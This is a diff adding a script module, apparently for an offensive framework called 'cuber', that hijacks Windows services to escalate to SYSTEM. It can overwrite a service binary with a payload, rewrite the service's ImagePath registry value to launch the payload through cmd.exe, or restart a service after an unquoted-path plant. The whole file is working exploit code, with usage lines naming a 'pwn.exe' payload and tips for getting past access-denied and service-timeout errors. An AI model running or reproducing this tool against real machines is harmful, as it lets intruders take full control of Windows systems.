@@ -1,0 +1,384 @@
+# win_svc_hijack.cube - exploit a hijackable Windows service (needs the
+# privileges identified by win_services_scan.cube: writable service binary
+# dir / writable binary / modifiable binPath).
+#
+# Usage (cuber console):
+#   cube> runbc ./win_svc_hijack.cube -- CorpUpdateSvc C:\Users\jdoe\pwn.exe replace
+#   cube> runbc ./win_svc_hijack.cube -- CorpUpdateSvc C:\Users\jdoe\pwn.exe binpath
+#   cube> runbc ./win_svc_hijack.cube -- CorpUpdateSvc - restart
+# Standalone:
+#   cuber.exe win_svc_hijack.bc CorpUpdateSvc C:\Users\jdoe\pwn.exe replace
+#
+# Modes:
+#   replace : StopService -> CopyFileW(payload -> service binary, overwrite)
+#             -> StartService. Use when the binary/its directory is writable
+#             (the win_services_scan "DIR/EXE WRITABLE" finding).
+#   binpath : rewrite the service ImagePath (REG_EXPAND_SZ under
+#             HKLM\SYSTEM\CurrentControlSet\Services\<svc>) to
+#             cmd.exe /c start "" "<payload>"  -> StartService. Use when
+#             you can only write the payload somewhere, NOT the service dir.
+#             NOTE: the canonical ChangeServiceConfigW needs 11 native FFI
+#             arguments; this cuber build caps ffi.call at 10, so the
+#             registry write is used (it needs write access to the key).
+#   restart : Stop (tolerant) -> Start, current binary untouched. Use for
+#             UNQUOTED PATH hijacks after planting "<first token>.exe" by hand
+#             (win_services_scan prints the planting dirs).
+#
+# WARN: the payload must be a SELF-CONTAINED RUNNER (e.g. a cuber embedded
+# payload or a standalone implant), NOT a Windows service executable: the SCM
+# kills non-conforming "services" ~30 s after start (error 1053) but the
+# payload has already executed, as LocalSystem.
+#
+# Zero fork: pure FFI (advapi32 SCM) - CopyFileW/ControlService/... only.
+#
+# META name: win_svc_hijack
+# META desc: hijack a service (replace binary / rewrite binPath / restart) and run as SYSTEM
+# META platform: windows
+# META pack: privesc
+# META arg: service "target service name (from win_services_scan)" required
+# META arg: payload_path "LOCAL payload path (unused in restart mode)" required
+# META arg: mode "hijack mode (needed privileges, cf header)" default=replace choices=replace,binpath,restart
+
+lib("advapi32.dll")
+extern("SC_HANDLE WINAPI OpenSCManagerW(LPCWSTR lpMachineName, LPCWSTR lpDatabaseName, DWORD dwDesiredAccess)")
+extern("SC_HANDLE WINAPI OpenServiceW(SC_HANDLE hSCManager, LPCWSTR lpServiceName, DWORD dwDesiredAccess)")
+extern("BOOL WINAPI QueryServiceConfigW(SC_HANDLE hService, void* lpServiceConfig, DWORD cbBufSize, LPDWORD pcbBytesNeeded)")
+extern("BOOL WINAPI QueryServiceStatus(SC_HANDLE hService, void* lpServiceStatus)")
+extern("BOOL WINAPI ControlService(SC_HANDLE hService, DWORD dwControl, void* lpServiceStatus)")
+extern("BOOL WINAPI StartServiceW(SC_HANDLE hService, DWORD dwNumServiceArgs, void* lpServiceArgVectors)")
+extern("LSTATUS WINAPI RegOpenKeyExW(HKEY hKey, LPCWSTR lpSubKey, DWORD ulOptions, DWORD samDesired, HKEY* phkResult)")
+extern("LSTATUS WINAPI RegSetValueExW(HKEY hKey, LPCWSTR lpValueName, DWORD Reserved, DWORD dwType, const BYTE* lpData, DWORD cbData)")
+extern("LSTATUS WINAPI RegCloseKey(HKEY hKey)")
+extern("BOOL WINAPI CloseServiceHandle(SC_HANDLE hService)")
+lib("kernel32.dll")
+extern("LPWSTR WINAPI lstrcpynW(LPWSTR lpString1, LPCWSTR lpString2, int iMaxLength)")
+extern("BOOL WINAPI CopyFileW(LPCWSTR lpExistingFileName, LPCWSTR lpNewFileName, BOOL bFailIfExists)")
+extern("DWORD WINAPI GetFileAttributesW(LPCWSTR lpFileName)")
+
+# ---- constants ---------------------------------------------------------
+SC_MANAGER_CONNECT = 0x0001
+SERVICE_QUERY_CONFIG = 0x0001
+SERVICE_QUERY_STATUS = 0x0004
+SERVICE_START = 0x0010
+SERVICE_STOP = 0x0020
+SERVICE_CONTROL_STOP = 0x0001
+SERVICE_STOPPED = 0x0001
+SERVICE_RUNNING = 0x0004
+ERROR_SERVICE_NOT_ACTIVE = 1062
+INVALID_ATTRS = 4294967295
+
+
+def hj_wstr_at(p):
+    if p == 0:
+        return ""
+    hj_r_buf = mem.new(4096)
+    mem.fill(hj_r_buf, 0, 4096, 0)
+    hj_r_ok = lstrcpynW(mem.ptr(hj_r_buf), p, 2048)
+    if hj_r_ok == 0:
+        return ""
+    return enc.utf16lez_to_str(mem.read(hj_r_buf, 0, 4096), 0, 2048)
+
+
+def hj_slice(s, a, b):
+    hj_sl_b = enc.utf8_bytes(s)
+    hj_sl_n = bytes.len(hj_sl_b)
+    hj_sl_a = a
+    hj_sl_e = b
+    if hj_sl_a < 0:
+        hj_sl_a = 0
+    if hj_sl_e > hj_sl_n:
+        hj_sl_e = hj_sl_n
+    if hj_sl_e <= hj_sl_a:
+        return ""
+    return enc.utf8_to_str(bytes.slice(hj_sl_b, hj_sl_a, hj_sl_e - hj_sl_a))
+
+
+def hj_dir_of(path):
+    hj_d_n = len(path)
+    hj_d_i = hj_d_n - 1
+    while hj_d_i >= 0:
+        if text.find(hj_slice(path, hj_d_i, hj_d_i + 1), "\\", 0) == 0:
+            return hj_slice(path, 0, hj_d_i)
+        hj_d_i = hj_d_i - 1
+    return ""
+
+
+def hj_file_exists(path):
+    hj_e_a = GetFileAttributesW(path)
+    if hj_e_a == INVALID_ATTRS:
+        return 0
+    return 1
+
+
+def hj_resolve_bin(bin):
+    # executable really launched by the SCM (quoted / unquoted prefixes)
+    hj_b_n = len(bin)
+    if hj_b_n == 0:
+        return ""
+    if text.startswith(bin, "\""):
+        hj_b_q = text.find(bin, "\"", 1)
+        if hj_b_q > 1:
+            return hj_slice(bin, 1, hj_b_q)
+        return hj_slice(bin, 1, hj_b_n)
+    hj_b_rest = bin
+    hj_b_cand = ""
+    hj_b_go = 1
+    while hj_b_go == 1:
+        hj_b_sp = text.find(hj_b_rest, " ", 0)
+        if hj_b_sp < 0:
+            hj_b_tok = hj_b_rest
+            hj_b_rest = ""
+        else:
+            hj_b_tok = hj_slice(hj_b_rest, 0, hj_b_sp)
+            hj_b_rest = hj_slice(hj_b_rest, hj_b_sp + 1, len(hj_b_rest))
+        if hj_b_cand == "":
+            hj_b_cand = hj_b_tok
+        else:
+            hj_b_cand = hj_b_cand + " " + hj_b_tok
+        if hj_file_exists(hj_b_cand) == 1:
+            return hj_b_cand
+        if hj_b_rest == "":
+            hj_b_go = 0
+    return hj_b_cand
+
+
+def hj_query_binpath(hSvc):
+    # NULL-safe two-pass QueryServiceConfigW; -> binPath string ("" on error,
+    # gle kept in hj_gle)
+    hj_q_need = mem.new(4)
+    mem.set_le(hj_q_need, 0, 4, 0)
+    QueryServiceConfigW(hSvc, 0, 0, mem.ptr(hj_q_need))
+    hj_q_sz = mem.get_le(hj_q_need, 0, 4)
+    if hj_q_sz <= 0:
+        hj_gle = ffi.last_err()
+        return ""
+    if hj_q_sz > 16384:
+        hj_q_sz = 16384
+    hj_q_cfg = mem.new(hj_q_sz)
+    if QueryServiceConfigW(hSvc, mem.ptr(hj_q_cfg), hj_q_sz, mem.ptr(hj_q_need)) == 0:
+        hj_gle = ffi.last_err()
+        return ""
+    return hj_wstr_at(mem.get_le(hj_q_cfg, 16, 8))
+
+
+def hj_stop_service(hSvc):
+    # tolerant stop: 1 stopped, 0 already stopped, -1 failed (hj_gle set)
+    hj_s_st = mem.new(36)
+    hj_s_ok = ControlService(hSvc, SERVICE_CONTROL_STOP, mem.ptr(hj_s_st))
+    if hj_s_ok == 0:
+        hj_gle = ffi.last_err()
+        if hj_gle == ERROR_SERVICE_NOT_ACTIVE:
+            return 0
+        return -1
+    # wait for STOPPED (max ~20 s, 500 ms steps)
+    hj_s_i = 0
+    while hj_s_i < 40:
+        hj_s_i = hj_s_i + 1
+        if QueryServiceStatus(hSvc, mem.ptr(hj_s_st)) == 0:
+            hj_gle = ffi.last_err()
+            return -1
+        if mem.get_le(hj_s_st, 4, 4) == SERVICE_STOPPED:
+            return 1
+        time.sleep_ms(500)
+    print("win_svc_hijack: service did not reach STOPPED within 20 s")
+    return -1
+
+
+def hj_already_stopped(hSvc):
+    hj_as_h = mem.new(36)
+    hj_as_rc = QueryServiceStatus(hSvc, mem.ptr(hj_as_h))
+    if hj_as_rc == 0:
+        return -1
+    if mem.get_le(hj_as_h, 4, 4) == SERVICE_STOPPED:
+        return 1
+    return 0
+
+def hj_start_service(hSvc):
+    hj_t_ok = StartServiceW(hSvc, 0, 0)
+    if hj_t_ok == 0:
+        hj_gle = ffi.last_err()
+        print("win_svc_hijack: StartServiceW failed, gle=", hj_gle,
+              " (1053 = payload not a service exe - it may STILL have executed)")
+        return 1
+    print("win_svc_hijack: StartServiceW OK")
+    return 0
+
+
+def main():
+    config.set("POLY", "FFI", 1)
+
+    hj_gle = 0
+
+    if sys.platform() != "windows":
+        print("win_svc_hijack: windows-only module (SCM/advapi32)")
+        return 1
+    if sys.ptr_size() != 8:
+        print("win_svc_hijack: FFI requires a 64-bit cuber build")
+        return 1
+
+    hj_a_n = args.count()
+    if hj_a_n < 2:
+        print("usage: win_svc_hijack <service> <payload_path> [mode=replace|binpath|restart]")
+        print(" (for mode=restart the payload path is ignored, pass '-')")
+        return 1
+
+    hj_a_svc = args.get(0)
+    hj_a_pl = args.get(1)
+    hj_a_mode = "replace"
+    if hj_a_n >= 3:
+        hj_a_mode = args.get(2)
+
+    print("== win_svc_hijack: service=", hj_a_svc, " payload=", hj_a_pl, " mode=", hj_a_mode, " ==")
+    print("WARN: payload must be a standalone runner (cuber embed), NOT a service exe;")
+
+    hj_m_h = OpenSCManagerW(0, 0, SC_MANAGER_CONNECT)
+    if hj_m_h == 0:
+        hj_gle = ffi.last_err()
+        print("win_svc_hijack: OpenSCManagerW failed, gle=", hj_gle)
+        return 1
+
+    # minimum rights per mode: service DACLs grant IU/SU only QUERY_CONFIG(CC)
+    # + START(SW) (+ LC/LO) - NOT QUERY_STATUS(DC) nor STOP(RP, admin-only);
+    # asking for everything denies the whole OpenServiceW with gle 5
+    hj_m_acc = SERVICE_QUERY_CONFIG + SERVICE_START
+    if hj_a_mode != "binpath":
+        hj_m_acc = hj_m_acc + SERVICE_QUERY_STATUS + SERVICE_STOP
+    hj_m_hsvc = OpenServiceW(hj_m_h, hj_a_svc, hj_m_acc)
+    hj_m_low = 0
+    if hj_m_hsvc == 0:
+        hj_gle = ffi.last_err()
+        if hj_gle == 5:
+            # partial rights: retry with a query-only mask. Modes needing
+            # STOP/START will report it later when they actually use them;
+            # `replace` on an alread-stopped service needs neither.
+            hj_m_hsvc = OpenServiceW(hj_m_h, hj_a_svc, SERVICE_QUERY_CONFIG + SERVICE_QUERY_STATUS)
+            if hj_m_hsvc != 0:
+                hj_m_low = 1
+                print("[*] reduced rights open (no STOP/START): stop/start steps may fail")
+        if hj_m_hsvc == 0:
+            print("win_svc_hijack: OpenServiceW(", hj_a_svc, ") failed, gle=", hj_gle,
+                  " (5 = DENIED: you lack the required rights on this service)")
+            CloseServiceHandle(hj_m_h)
+            return 1
+
+    # original binPath (keep for the restore hint / replace target)
+    hj_m_bin = hj_query_binpath(hj_m_hsvc)
+    if hj_m_bin == "":
+        print("win_svc_hijack: cannot read service config, gle=", hj_gle)
+        CloseServiceHandle(hj_m_hsvc)
+        CloseServiceHandle(hj_m_h)
+        return 1
+    print("current binPath: ", hj_m_bin)
+
+    # ---- mode dispatch ---------------------------------------------------
+    if hj_a_mode == "replace":
+        hj_m_tgt = hj_resolve_bin(hj_m_bin)
+        if hj_m_tgt == "":
+            print("win_svc_hijack: could not resolve a binary from binPath")
+            CloseServiceHandle(hj_m_hsvc)
+            CloseServiceHandle(hj_m_h)
+            return 1
+        if hj_file_exists(hj_a_pl) == 0:
+            print("win_svc_hijack: payload not found: ", hj_a_pl)
+            CloseServiceHandle(hj_m_hsvc)
+            CloseServiceHandle(hj_m_h)
+            return 1
+        print("target binary: ", hj_m_tgt)
+
+        hj_m_alr = hj_already_stopped(hj_m_hsvc)
+        if hj_m_alr == 1:
+            print("[*] service already STOPPED - skipping the ControlService stop")
+        hj_m_stop = 0
+        if hj_m_alr != 1:
+            hj_m_stop = hj_stop_service(hj_m_hsvc)
+        if hj_m_stop == -1:
+            print("win_svc_hijack: stop failed, gle=", hj_gle, " (5 = denied, 1051 = dependents)")
+            CloseServiceHandle(hj_m_hsvc)
+            CloseServiceHandle(hj_m_h)
+            return 1
+        if hj_m_stop == 0:
+            print("[*] service already stopped")
+
+        print("[*] overwriting binary with payload (CopyFileW, bFailIfExists=FALSE)...")
+        if CopyFileW(hj_a_pl, hj_m_tgt, 0) == 0:
+            hj_gle = ffi.last_err()
+            print("win_svc_hijack: CopyFileW FAILED, gle=", hj_gle,
+                  " (32 = sharing violation, 5 = denied, 3 = path missing)")
+            CloseServiceHandle(hj_m_hsvc)
+            CloseServiceHandle(hj_m_h)
+            return 1
+        print("[+] binary replaced")
+
+        print("[*] starting service...")
+        hj_m_rc = hj_start_service(hj_m_hsvc)
+
+    else:
+        if hj_a_mode == "binpath":
+            # NOTE: ChangeServiceConfigW would be the canonical API, but this
+            # VM build caps FFI calls at 10 native arguments and it takes 11,
+            # so we write HKLM\...\Services\<svc>\ImagePath (REG_EXPAND_SZ)
+            # directly - the SCM reads ImagePath at each start.
+            hj_m_new = "cmd.exe /c start \"\" \"" + hj_a_pl + "\""
+            hj_m_raw = 0
+            # raw=<literal> : set ImagePath verbatim, no service start (restore/cleanup)
+            if text.startswith(hj_a_pl, "raw=") == 1:
+                hj_m_new = text.replace(hj_a_pl, "raw=", "")
+                hj_m_raw = 1
+            print("[*] writing ImagePath=", hj_m_new)
+            hj_r_sub = "SYSTEM\\CurrentControlSet\\Services\\" + hj_a_svc
+            hj_r_hkey = mem.new(8)
+            mem.set_le(hj_r_hkey, 0, 8, 0)
+            hj_r_st = RegOpenKeyExW(0x80000002, hj_r_sub, 0, 0x0002 + 0x0001, mem.ptr(hj_r_hkey))
+            if hj_r_st != 0:
+                print("win_svc_hijack: RegOpenKeyW FAILED, lstatus=", hj_r_st,
+                      " (5 = denied: you need write access to the service key)")
+                CloseServiceHandle(hj_m_hsvc)
+                CloseServiceHandle(hj_m_h)
+                return 1
+            hj_r_data = enc.utf16lez(hj_m_new)
+            hj_r_m = mem.new(bytes.len(hj_r_data))
+            mem.write(hj_r_m, 0, hj_r_data)
+            hj_r_st2 = RegSetValueExW(mem.get_le(hj_r_hkey, 0, 8), "ImagePath",
+                                      0, 2, mem.ptr(hj_r_m), bytes.len(hj_r_data))
+            RegCloseKey(mem.get_le(hj_r_hkey, 0, 8))
+            if hj_r_st2 != 0:
+                print("win_svc_hijack: RegSetValueExW FAILED, lstatus=", hj_r_st2)
+                CloseServiceHandle(hj_m_hsvc)
+                CloseServiceHandle(hj_m_h)
+                return 1
+            print("[+] ImagePath updated (restore later to:")
+            print("    ImagePath=\"", hj_m_bin, "\")")
+            if hj_m_raw == 1:
+                print("[*] raw mode: no service start (restore/cleanup)")
+            else:
+                time.sleep_ms(1500)
+                print("[*] starting service...")
+                hj_m_rc = hj_start_service(hj_m_hsvc)
+
+        else:
+            if hj_a_mode == "restart":
+                print("[*] stopping service (tolerant)...")
+                hj_m_stop = hj_stop_service(hj_m_hsvc)
+                if hj_m_stop == -1:
+                    print("win_svc_hijack: stop failed, gle=", hj_gle)
+                    CloseServiceHandle(hj_m_hsvc)
+                    CloseServiceHandle(hj_m_h)
+                    return 1
+                if hj_m_stop == 0:
+                    print("[*] service already stopped")
+                print("[*] starting service...")
+                hj_m_rc = hj_start_service(hj_m_hsvc)
+            else:
+                print("win_svc_hijack: unknown mode '", hj_a_mode,
+                      "' (expected replace|binpath|restart)")
+                hj_m_rc = 1
+
+    CloseServiceHandle(hj_m_hsvc)
+    CloseServiceHandle(hj_m_h)
+    if hj_m_rc == 0:
+        print("[+] payload dispatched - expect it running as the service account")
+        return 0
+    return 1
+
+
+main()
